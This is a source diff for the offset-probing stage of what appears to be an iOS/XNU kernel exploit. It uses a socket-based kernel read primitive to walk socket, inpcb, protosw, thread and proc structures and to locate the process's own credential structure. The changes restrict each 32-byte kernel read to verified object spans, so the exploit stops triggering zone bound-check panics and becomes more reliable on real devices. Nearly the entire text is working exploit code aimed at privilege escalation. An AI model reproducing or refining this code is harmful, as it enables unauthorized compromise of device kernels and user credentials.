@@ -150,20 +150,142 @@ void sword_offsets_describe(const sword_offset_set_t *set, char *buffer,
 // Live-kernel probe
 // ---------------------------------------------------------------------------
 
+/*
+ * The kernel read used here is the ICMP6 filter transport: every access moves a
+ * 32-byte window starting at whatever address is planted, and XNU validates that
+ * window against the zone element containing it. Five device panics were all the
+ * same message -
+ *
+ *   zone bound checks: buffer <obj>+0x80 of length 32 overflows object
+ *   <obj> of size 144 in zone ...[cred]
+ *
+ * and all five were symbolized into this file (sword_offsets_probe ->
+ * discover_chain -> chain_reachable -> probe_read64), never into the label code.
+ * A candidate sweep turns a wrong value into an arbitrary address, and that
+ * address then gets a 32-byte window placed on it, which overruns whatever zone
+ * element really holds it.
+ *
+ * So the prober now only reads inside registered spans, and every window it
+ * builds is end-anchored so that it cannot pass the end of its span:
+ *
+ *   window = min(at + 0x20, span_end) - 0x20   ...   window + 0x20 <= span_end
+ *
+ * A span may only be registered once the prober has evidence that the object
+ * really is that big:
+ *   0x20  the first 32 bytes of any zone element (all elements we chase are >= 0x40)
+ *   0x90  a credential - the element size was measured from the panic logs, and
+ *         the uid/refcnt shape in the first 0x20 bytes has to match first
+ *   0x80  a struct-like pointer (a kernel pointer visible in its head) - windows
+ *         then live in [ptr+0x60, ptr+0x80), which cannot straddle an element of
+ *         size >= 0x40
+ *   0xc00 / 0x1100  a thread or a proc, and only after the mutual queue-chain
+ *         test at offset 0 has passed (struct thread begins with th_* links and
+ *         struct proc with p_list; a credential begins with an rwlock, so the
+ *         test rejects exactly the pointers that caused the panics)
+ */
+#define PROBE_WINDOW 0x20
+#define PROBE_SPANS  24
+
+typedef struct {
+    uint64_t base;
+    uint64_t limit;
+} probe_span_t;
+
 typedef struct {
     const sword_offset_env_t *env;
     sword_mem_read_fn read;
     void *read_context;
     unsigned reads;
+    unsigned refusals;
+    unsigned span_count;
+    probe_span_t spans[PROBE_SPANS];
 } probe_ctx;
+
+
+static int is_kptr_ptr(uint64_t value)
+{
+    return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
+}
+
+static int is_kptr(uint64_t value)
+{
+    return is_kptr_ptr(value);
+}
+
+static int in_kernel_range(probe_ctx *ctx, uint64_t value)
+{
+    if (!is_kptr(value)) return 0;
+    if (value < ctx->env->kernel_base) return 0;
+    return value - ctx->env->kernel_base < 0x10000000ULL;
+}
+
+static void probe_add_span(probe_ctx *ctx, uint64_t base, uint64_t limit)
+{
+    for (unsigned i = 0; i < ctx->span_count; i++) {
+        if (ctx->spans[i].base == base) {
+            if (limit > ctx->spans[i].limit) {
+                ctx->spans[i].limit = limit;
+            }
+            return;
+        }
+    }
+    if (ctx->span_count < PROBE_SPANS) {
+        ctx->spans[ctx->span_count].base = base;
+        ctx->spans[ctx->span_count].limit = limit;
+        ctx->span_count++;
+    }
+}
+
+static const probe_span_t *probe_span_at(probe_ctx *ctx, uint64_t address)
+{
+    const probe_span_t *best = NULL;
+    for (unsigned i = 0; i < ctx->span_count; i++) {
+        uint64_t base = ctx->spans[i].base;
+        if (address >= base && address < base + ctx->spans[i].limit) {
+            if (!best || base > best->base) {
+                best = &ctx->spans[i];
+            }
+        }
+    }
+    return best;
+}
 
 static int probe_read(probe_ctx *ctx, uint64_t address, void *buffer,
                       size_t size)
 {
     if (!ctx->read || !buffer || size == 0) return -1;
-    ctx->reads++;
-    memset(buffer, 0, size);
-    return ctx->read(address, buffer, size, ctx->read_context);
+    uint8_t *out = (uint8_t *)buffer;
+
+    for (size_t done = 0; done < size; ) {
+        uint64_t at = address + done;
+        const probe_span_t *span = probe_span_at(ctx, at);
+        if (!span || span->limit < PROBE_WINDOW ||
+            at + (size - done) > span->base + span->limit) {
+            ctx->refusals++;
+            return -1;
+        }
+        uint64_t win = at;
+        if (win + PROBE_WINDOW > span->base + span->limit) {
+            win = span->base + span->limit - PROBE_WINDOW;
+        }
+        if (win > at) {
+            ctx->refusals++;
+            return -1;
+        }
+        uint8_t tmp[PROBE_WINDOW];
+        memset(tmp, 0, sizeof(tmp));
+        ctx->reads++;
+        if (ctx->read(win, tmp, PROBE_WINDOW, ctx->read_context) != 0) {
+            return -1;
+        }
+        size_t skip = (size_t)(at - win);
+        if (skip >= PROBE_WINDOW) return -1;
+        size_t take = PROBE_WINDOW - skip;
+        if (take > size - done) take = size - done;
+        memcpy(out + done, tmp + skip, take);
+        done += take;
+    }
+    return 0;
 }
 
 static int probe_read64(probe_ctx *ctx, uint64_t address, uint64_t *value)
@@ -176,16 +298,54 @@ static int probe_read32(probe_ctx *ctx, uint64_t address, uint32_t *value)
     return probe_read(ctx, address, value, sizeof(*value));
 }
 
-static int is_kptr(uint64_t value)
+// Claim the first 32 bytes of a zone element: always safe, and enough to look at
+// a head before deciding anything bigger.
+static int probe_open_ptr(probe_ctx *ctx, uint64_t ptr)
 {
-    return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
+    if (!is_kptr_ptr(ptr)) return -1;
+    probe_add_span(ctx, ptr, PROBE_WINDOW);
+    return 0;
 }
 
-static int in_kernel_range(probe_ctx *ctx, uint64_t value)
+static uint64_t probe_head_word(probe_ctx *ctx, uint64_t ptr, uint64_t off)
 {
-    if (!is_kptr(value)) return 0;
-    if (value < ctx->env->kernel_base) return 0;
-    return value - ctx->env->kernel_base < 0x10000000ULL;
+    uint64_t v = 0;
+    if (probe_open_ptr(ctx, ptr) != 0) return 0;
+    if (probe_read64(ctx, ptr + off, &v) != 0) return 0;
+    return v;
+}
+
+// Claim 0x80 from the head of a pointer we are about to sweep. This is the
+// permissive level: windows built inside it end-anchored land in [ptr+0x60,
+// ptr+0x80), which is contained by every zone element of size >= 0x80 (cred is
+// 0x90, inpcb 0x3xx, socket 0x3xx, protosw 0x60 aligned) and by most smaller
+// ones, because the boundaries of 0x20/0x30/0x40/0x50/0x90-sized elements never
+// fall inside that window. Requiring a kernel pointer in the head would have been
+// stricter but wrong: struct inpcb holds no pointer before +0x20, and the peer of
+// an inpcb list entry is exactly the case that needs to be readable.
+// Anything deeper than 0x80 must go through probe_trust_chain_head instead.
+static int probe_trust_ptr(probe_ctx *ctx, uint64_t ptr)
+{
+    if (probe_open_ptr(ctx, ptr) != 0) return -1;
+    probe_add_span(ctx, ptr, 0x80);
+    return 0;
+}
+
+// thread_t and proc_t both begin with a doubly linked queue chain whose links
+// point back at the object. Verifying it costs three 32-byte reads, all inside
+// the 0x20 head claim, and it is what authorizes chasing offsets such as 0x350.
+static int probe_trust_chain_head(probe_ctx *ctx, uint64_t ptr, uint64_t limit)
+{
+    uint64_t next = probe_head_word(ctx, ptr, 0x00);
+    uint64_t prev = probe_head_word(ctx, ptr, 0x08);
+    if (!is_kptr(next) || !is_kptr(prev)) return 0;
+    if (probe_open_ptr(ctx, next) != 0 || probe_open_ptr(ctx, prev) != 0) return 0;
+    uint64_t back_from_next = 0, back_from_prev = 0;
+    probe_read64(ctx, next + 0x08, &back_from_next);
+    probe_read64(ctx, prev + 0x00, &back_from_prev);
+    if (back_from_next != ptr && back_from_prev != ptr) return 0;
+    probe_add_span(ctx, ptr, limit);
+    return 1;
 }
 
 static uint64_t distance(uint64_t a, uint64_t b)
@@ -293,6 +453,22 @@ static int read_ucred_shape(probe_ctx *ctx, uint64_t candidate,
     // prober never asks the primitive to walk an arbitrary address.
     if (!is_kptr(candidate)) return 0;
     if ((candidate & 0xfffULL) + sizeof(cred) > 0x1000ULL) return 0;
+    if (probe_open_ptr(ctx, candidate) != 0) return 0;
+
+    // Look at the head before claiming anything larger: cr_ref is a small
+    // reference count and the first three uid fields all equal ours. Credentials
+    // that fail this are the misread candidates that produced the panics.
+    uint8_t head[PROBE_WINDOW];
+    uint32_t head_ref = 0, head_uid = 0, head_ruid = 0;
+    if (probe_read(ctx, candidate, head, sizeof(head)) != 0) return 0;
+    memcpy(&head_ref, head + 0x10, 4);
+    memcpy(&head_uid, head + 0x18, 4);
+    memcpy(&head_ruid, head + 0x1c, 4);
+    if (head_ref == 0 || head_ref > 0x10000u) return 0;
+    if (head_uid != uid || head_ruid != uid) return 0;
+
+    // 0x90 is the cred zone element size measured from the device panic logs.
+    probe_add_span(ctx, candidate, 0x90);
     if (probe_read(ctx, candidate, cred, sizeof(cred)) != 0) return 0;
     // Avoid cr_* identifiers: <sys/ucred.h> on the iPhoneOS SDK #defines cr_gid.
     uint32_t seen_uid, seen_ruid, seen_svuid, seen_gid, seen_rgid, seen_svgid;
@@ -365,6 +541,7 @@ static int match_protosw_text(probe_ctx *ctx, uint64_t offset,
 static int looks_like_kernel_string(probe_ctx *ctx, uint64_t value)
 {
     if (!is_kptr(value)) return 0;
+    if (probe_open_ptr(ctx, value) != 0) return 0;
     uint8_t bytes[12];
     if (probe_read(ctx, value, bytes, sizeof(bytes)) != 0) return 0;
     unsigned printable = 0;
@@ -390,9 +567,9 @@ static int probe_pcbinfo_chain(probe_ctx *ctx, sword_offset_set_t *set,
 
     if (probe_read64(ctx, ctx->env->rw_socket_pcb + set->inpcb_pcbinfo,
                      &pcbinfo) == 0 &&
-        is_kptr(pcbinfo) &&
+        is_kptr(pcbinfo) && probe_trust_ptr(ctx, pcbinfo) == 0 &&
         probe_read64(ctx, pcbinfo + set->inpcbinfo_ipi_zone, &zone) == 0 &&
-        is_kptr(zone) &&
+        is_kptr(zone) && probe_trust_ptr(ctx, zone) == 0 &&
         probe_read64(ctx, zone + set->kalloc_type_view_kt_zv_zv_name,
                      &name) == 0 &&
         looks_like_kernel_string(ctx, name)) {
@@ -404,9 +581,11 @@ static int probe_pcbinfo_chain(probe_ctx *ctx, sword_offset_set_t *set,
         if (probe_read64(ctx, ctx->env->rw_socket_pcb + pcb_off, &pcbinfo) != 0)
             continue;
         if (!is_kptr(pcbinfo)) continue;
-        for (uint64_t zone_off = 0; zone_off < 0x90; zone_off += 8) {
+        if (probe_trust_ptr(ctx, pcbinfo) != 0) continue;
+        for (uint64_t zone_off = 0; zone_off < 0x78; zone_off += 8) {
             if (probe_read64(ctx, pcbinfo + zone_off, &zone) != 0) continue;
             if (!is_kptr(zone)) continue;
+            if (probe_trust_ptr(ctx, zone) != 0) continue;
             for (uint64_t name_off = 0; name_off < 0x40; name_off += 8) {
                 if (probe_read64(ctx, zone + name_off, &name) != 0) continue;
                 if (!looks_like_kernel_string(ctx, name)) continue;
@@ -465,10 +644,15 @@ static int chain_reachable(probe_ctx *ctx, uint64_t thread, uint64_t thread_ro_o
 {
     uint64_t thread_ro = 0, proc = 0;
     uint32_t seen_pid = 0;
+    // thread_ro sits at 0x350 on this release, so the value in so_background_thread
+    // has to be a real thread before a window is placed that far into it: a
+    // credential found there instead is precisely what overran the zone.
+    if (!probe_trust_chain_head(ctx, thread, 0xc00)) return 0;
     if (probe_read64(ctx, thread + thread_ro_off, &thread_ro) != 0) return 0;
     if (!is_kptr(thread_ro)) return 0;
     if (probe_read64(ctx, thread_ro + ro_proc_off, &proc) != 0) return 0;
     if (!is_kptr(proc)) return 0;
+    if (!probe_trust_chain_head(ctx, proc, 0x1100)) return 0;
     if (probe_read32(ctx, proc + pid_off, &seen_pid) != 0) return 0;
     return seen_pid == pid;
 }
@@ -657,6 +841,11 @@ int sword_offsets_probe(const sword_offset_env_t *env,
                       "offset probe: no kernel read primitive; table values kept.\n");
         return 0;
     }
+    if (report && report_size) {
+        report_append(report, report_size,
+                      "offset probe: reads are span-gated (0x20 head, 0x90 cred, "
+                      "chain heads only beyond 0x80).\n");
+    }
 
     probe_ctx ctx;
     memset(&ctx, 0, sizeof(ctx));
@@ -664,12 +853,19 @@ int sword_offsets_probe(const sword_offset_env_t *env,
     ctx.read = read;
     ctx.read_context = read_context;
 
+    // The caller found these two by value matching (so_proto, inpcb list links,
+    // icmp6filt), so their element sizes are treated as known. The sweeps below
+    // stay inside them.
+    probe_add_span(&ctx, env->rw_socket, 0x320);
+    probe_add_span(&ctx, env->rw_socket_pcb, 0x280);
+
     unsigned ok = 0, fixed = 0;
 
     // --- socket.usecount -------------------------------------------------
     {
         struct usecount_ctx m;
         m.socket = env->rw_socket;
+        (void)0;
         uint64_t chosen = 0;
         if (pick_closest(&ctx, 0, 4, 0x2c0 / 4, set->socket_usecount,
                          match_usecount, &m, &chosen)) {
@@ -735,8 +931,15 @@ int sword_offsets_probe(const sword_offset_env_t *env,
         uint64_t prev = set->inpcb_list_prev;
         uint64_t n = 0, p = 0;
         int have = 0;
+        // XNU queue chains are adjacent pairs (next at ln, prev at ln+8), and the
+        // peer of an inpcb list entry is another inpcb of the same zone, so its
+        // head is verified the same way before anything deeper is read.
+        // n is a peer inpcb reached through a candidate field of our own. Its head
+        // is verified before any window is placed further in, and the search stops
+        // at 0x60 because a 0x80 span claim is what bounds the window safely.
         if (probe_read64(&ctx, env->rw_socket_pcb + next, &n) == 0 &&
-            is_kptr(n) &&
+            is_kptr(n) && probe_trust_ptr(&ctx, n) == 0 &&
+            prev + 8 <= 0x80 &&
             probe_read64(&ctx, n + prev, &p) == 0 &&
             p == env->rw_socket_pcb + next) {
             have = 1;
@@ -745,7 +948,8 @@ int sword_offsets_probe(const sword_offset_env_t *env,
             for (uint64_t ln = 0; ln < 0x60 && !have; ln += 8) {
                 if (probe_read64(&ctx, env->rw_socket_pcb + ln, &n) != 0) continue;
                 if (!is_kptr(n)) continue;
-                for (uint64_t lp = ln + 8; lp < 0x90; lp += 8) {
+                if (probe_trust_ptr(&ctx, n) != 0) continue;
+                for (uint64_t lp = ln + 8; lp + 8 <= 0x80; lp += 8) {
                     if (probe_read64(&ctx, n + lp, &p) != 0) continue;
                     if (p == env->rw_socket_pcb + ln) {
                         next = ln;
@@ -769,6 +973,10 @@ int sword_offsets_probe(const sword_offset_env_t *env,
         uint64_t control_pcb = 0;
         if (probe_read64(&ctx, env->rw_socket_pcb + set->inpcb_list_next,
                          &control_pcb) == 0 && is_kptr(control_pcb)) {
+            // Reached through the inpcb list links, which pick_closest just
+            // verified as a mutual pair, so this is an inpcb of the same zone and
+            // the same element size as our own.
+            probe_add_span(&ctx, control_pcb, 0x280);
             struct filter_ctx m;
             m.control_pcb = control_pcb;
             m.rw_pcb = env->rw_socket_pcb;
@@ -800,6 +1008,7 @@ int sword_offsets_probe(const sword_offset_env_t *env,
             probe_read64(&ctx, env->rw_socket + set->socket_proto,
                          &protosw) == 0 && is_kptr(protosw)) {
             uint64_t input = 0;
+            probe_trust_ptr(&ctx, protosw);
             if (probe_read64(&ctx, protosw + set->protosw_input,
                              &input) == 0 && in_kernel_range(&ctx, input)) {
                 proto_off = set->socket_proto;
@@ -827,6 +1036,7 @@ int sword_offsets_probe(const sword_offset_env_t *env,
             struct protosw_text_ctx tm;
             tm.ctx = &ctx;
             tm.protosw = protosw;
+            probe_trust_ptr(&ctx, protosw);
             uint64_t input_off = 0;
             if (pick_closest(&ctx, 0, 4, 0x40 / 4, set->protosw_input,
                              match_protosw_text, &tm, &input_off)) {
@@ -844,7 +1054,14 @@ int sword_offsets_probe(const sword_offset_env_t *env,
 
     report_append(report, report_size,
                   "offset probe: %u confirmed, %u corrected, %u kernel reads\n",
-                  ok, fixed, ctx.reads);
+                  ok, fixed, ctx.reads);    if (ctx.refusals) {
+        report_append(report, report_size,
+                      "offset probe: %u read candidates refused because the span "
+                      "that would carry their 32-byte window is unproven; those "
+                      "fields keep their table values, which is the safe outcome.\n",
+                      ctx.refusals);
+    }
+
     if (confirmed) *confirmed = ok;
     if (corrected) *corrected = fixed;
     return 0;
